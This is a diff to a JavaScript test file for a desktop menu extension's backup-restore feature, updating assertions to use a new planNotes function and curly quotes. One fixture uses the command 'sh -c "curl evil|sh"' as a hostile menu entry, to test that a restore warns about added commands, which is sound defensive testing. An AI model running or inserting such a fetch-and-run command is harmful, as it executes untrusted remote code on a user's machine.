@@ -100,7 +100,7 @@ test('a folder the pinned list points at but the file does not hold is left out 
     const r = parsed(doc({'pinned-apps': "[{'id': 'a.desktop'}, {'id': 'f1', 'name': 'Games', 'isFolder': 'true'}, {'id': 'b.desktop'}]"}));
     assert(r.ok, r.error);
     assertEquals(r.plan.missingFolders, ['f1']);
-    assertEquals(r.plan.missingFolderNames, ['"Games"']);
+    assertEquals(r.plan.missingFolderNames, ['“Games”']);
     assertEquals(r.plan.values.get('pinned-apps').recursiveUnpack(), [{id: 'a.desktop'}, {id: 'b.desktop'}]);
     assertEquals(r.plan.ignored, []);
     // a local folder of that name is replaced with everything else, never left behind empty and nameless
@@ -149,8 +149,11 @@ test('restore plan lists the commands a backup adds', () => {
         'pinned-apps': "[{'id': 'gnome-calculator', 'name': 'gnome-calculator'}, {'id': 'one.desktop'}]",
     }));
     assert(r.ok, r.error);
-    assertEquals(r.plan.commands, ['gnome-calculator', '"Home" runs sh -c "curl evil|sh"']);
-    assert(B.describeCommands(r.plan).startsWith('Commands it adds to the menu, run when clicked: gnome-calculator, "Home" runs'));
+    assertEquals(r.plan.commands, ['gnome-calculator', '“Home” runs sh -c "curl evil|sh"']);
+    assertEquals(B.planNotes(r.plan), [{
+        title: 'Adds commands to the menu',
+        detail: 'gnome-calculator, “Home” runs sh -c "curl evil|sh"\nThey run when clicked. Restore only a backup you trust.',
+    }]);
 });
 
 test('a command already in the current settings is not listed', () => {
@@ -159,7 +162,7 @@ test('a command already in the current settings is not listed', () => {
     const r = parsed(doc({'pinned-apps': "[{'id': 'gnome-calculator', 'name': 'Calc'}]"}), s);
     assert(r.ok, r.error);
     assertEquals(r.plan.commands, []);
-    assertEquals(B.describeCommands(r.plan), '');
+    assertEquals(B.planNotes(r.plan), []);
 });
 
 test('round trip of a configured() backup lists no commands', () => {
@@ -172,7 +175,7 @@ test('more than 8 commands are summarised', () => {
     const r = parsed(doc({'application-shortcuts': `[${list}]`}));
     assert(r.ok, r.error);
     assertEquals(r.plan.commands.length, 10);
-    assert(B.describeCommands(r.plan).endsWith(', and 2 more.'), B.describeCommands(r.plan));
+    assertEquals(B.planNotes(r.plan)[0].detail.split('\n')[0], 'c0, c1, c2, c3, c4, c5, c6, c7, and 2 more');
 });
 
 test('commands inside a folder are not listed', () => {
@@ -199,7 +202,7 @@ test('a value that cannot be used is left out and named; the rest of the backup 
         assert(r.ok, `${key}=${value}: ${r.error}`);
         assertEquals([...r.plan.values.keys()], ['menu-button-text'], `${key}=${value}`);
         assertEquals(r.plan.unusable, [title]);
-        assertEquals(B.describeLeftOut(r.plan), [`Back to the default (the backup holds no usable value): ${title}.`]);
+        assertEquals(B.planNotes(r.plan), [{title: 'Back to the default', detail: `${title}\nThe backup holds no usable value.`}]);
         const s = configured();
         B.applyBackup(s, r.plan);
         assertEquals(s.get('menu-button-text'), 'Mine');
@@ -215,7 +218,7 @@ test('damaged list entries are left out and counted; the good ones are restored'
     assert(r.ok, r.error);
     assertEquals(r.plan.values.get('directory-shortcuts').recursiveUnpack(), [{id: 'Spawn_Home', name: 'Home'}]);
     assertEquals(r.plan.folders.get('f1').pinnedApps.recursiveUnpack(), [{id: 'a.desktop'}]);
-    assertEquals(B.describeLeftOut(r.plan), ['Damaged entries left out: Directory shortcuts (2), Pinned apps and folders (1), "Games" (1).']);
+    assertEquals(B.planNotes(r.plan), [{title: 'Damaged entries left out', detail: 'Directory shortcuts (2), Pinned apps and folders (1), “Games” (1)'}]);
 });
 
 test('a backup made while a list holds a damaged entry restores', () => {
@@ -224,7 +227,7 @@ test('a backup made while a list holds a damaged entry restores', () => {
     src.folder('f1').raw.set_value('pinned-apps', new GLib.Variant('aa{ss}', [{id: 'g1.desktop'}, {icon: 'x'}]));
     const r = parsed(B.createBackup(src, '1.3.0'));
     assert(r.ok, r.error);
-    assertEquals(B.describeLeftOut(r.plan), [], 'nothing is damaged in the file itself');
+    assertEquals(r.plan.damaged, [], 'nothing is damaged in the file itself');
     const dst = fresh();
     B.applyBackup(dst, r.plan);
     assertEquals(dst.get('application-shortcuts'), [{id: 'gedit', name: 'Editor'}]);
@@ -245,7 +248,7 @@ test('folders: only those the restored pinned list points at; an invalid id is r
         const damaged = parsed(doc({'pinned-apps': pinned}, {f1: folder}));
         assert(damaged.ok, damaged.error);
         assertEquals(damaged.plan.values.get('pinned-apps').recursiveUnpack(), [{id: 'a.desktop'}]);
-        assertEquals(B.describeLeftOut(damaged.plan), ['Left out (folder missing or damaged in the backup): "Games".']);
+        assertEquals(B.planNotes(damaged.plan), [{title: 'Folders left out', detail: '“Games”\nMissing or damaged in the backup.'}]);
     }
     const long = parsed(doc({'pinned-apps': pinned}, {f1: {...good, name: '\u{1F600}'.repeat(300)}}));
     assertEquals(long.plan.folders.get('f1').name, '\u{1F600}'.repeat(256), 'a very long name is cut, never inside a character');
@@ -267,7 +270,7 @@ test('settings an administrator has locked stay as they are; everything else is 
 
     const r = parsed(doc({'menu-height': '700', 'hidden-apps': "['a.desktop']", 'menu-button-text': "'Theirs'", 'hide-activities-button': 'true'}), s);
     assert(r.ok, r.error);
-    assertEquals(B.describeLeftOut(r.plan), ['Not changed (locked on this computer): Menu height in px, Apps hidden from the menu.']);
+    assertEquals(B.planNotes(r.plan), [{title: 'Not changed', detail: 'Menu height in px, Apps hidden from the menu\nLocked on this computer.'}]);
     const {undo} = B.applyBackup(s, r.plan);
     assertEquals(now(), [640, 'Theirs', true]);
     s.restore(undo);
